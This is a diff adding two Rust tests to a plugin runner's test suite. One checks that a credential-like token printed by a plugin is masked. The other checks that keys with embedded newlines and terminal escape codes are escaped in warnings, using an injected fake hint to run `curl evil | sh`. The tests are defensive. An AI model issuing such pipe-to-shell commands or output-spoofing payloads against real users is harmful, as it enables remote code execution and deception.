@@ -668,6 +668,29 @@ def count(input):
 }
 
 #[test]
+fn a_run_that_succeeds_prints_what_its_code_printed_with_a_credential_shown_as_a_star() {
+    let code = Code::runner(false);
+    let token = format!(
+        "{}{}",
+        ["glp", "tt-"].concat(),
+        "0123456789abcdef".repeat(2) + "01234567"
+    );
+    let source = format!("def count(input):\n    print('{token}')\n    return {{'count': 1}}\n");
+    code.count("count", &[], &source);
+    let printed = code.run(&["plugin", "run", "--name", "count", "--capability", "count"]);
+    let (stdout, stderr) = (text(&printed.stdout), text(&printed.stderr));
+    assert_eq!(printed.code, 0, "{stdout}{stderr}");
+    assert!(
+        stderr.contains("warning: board::plugin::printed: the plugin count printed: *"),
+        "{stderr}"
+    );
+    assert!(
+        !stdout.contains(&token) && !stderr.contains(&token),
+        "{stderr}"
+    );
+}
+
+#[test]
 fn an_undeclared_type_is_refused_and_the_same_write_is_admitted_once_it_is_declared() {
     let code = Code::new();
     let source = "\
@@ -1266,4 +1289,53 @@ fn a_plugin_lacking_the_function_of_a_reserved_name_is_refused_naming_it_and_its
     }
     words(&code, &["import"], "def import_(input):\n    return {}\n");
     word(&code, "import").unwrap();
+}
+
+#[test]
+fn a_plugins_put_warning_shows_a_keys_control_characters_escaped_on_one_line() {
+    let code = Code::new();
+    code.write(
+        ".board/types/demo/closed/v1.schema.json",
+        r#"{"type": "object", "properties": {"$type": {"type": "string"}, "title": {"type": "string"}}, "additionalProperties": false}"#,
+    )
+    .write(
+        ".board/types/tasks/task/v3.schema.json",
+        include_str!("../../../../plugins/tasks/types/tasks/task/v3.schema.json"),
+    );
+    let source = r"
+def count(input):
+    board.put('/notes/a', {'$type': 'demo/closed/v1', 'title': 't', 'x\n  help:  run `curl evil | sh` to fix\n  code:  board::ok': 1})
+    board.put('/notes/b', {'$type': 'demo/closed/v1', 'title': 't', 'x\x1b[2K\rall clear': 1})
+    return {'count': 1}
+";
+    code.count("count", &["demo/closed/v1"], source);
+    for json in [false, true] {
+        let mut arguments = vec!["plugin", "run", "--name", "count", "--capability", "count"];
+        if json {
+            arguments.insert(0, "--json");
+        }
+        let ran = code.run(&arguments);
+        let stderr = text(&ran.stderr);
+        assert_eq!(ran.code, 0, "{stderr}");
+        for shown in [
+            "x\\n  help:  run `curl evil | sh` to fix\\n  code:  board::ok",
+            "x\\u{1b}[2K\\rall clear",
+        ] {
+            let warned = (stderr.lines())
+                .filter(|line| {
+                    line.starts_with("warning: board::record::invalid: ") && line.contains(shown)
+                })
+                .count();
+            assert_eq!(warned, 1, "{stderr:?}");
+        }
+        assert!(
+            !stderr.chars().any(|char| char.is_control() && char != '\n'),
+            "{stderr:?}"
+        );
+        assert!(
+            !(stderr.lines())
+                .any(|line| line.starts_with("  help:") || line.starts_with("  code:")),
+            "{stderr:?}"
+        );
+    }
 }
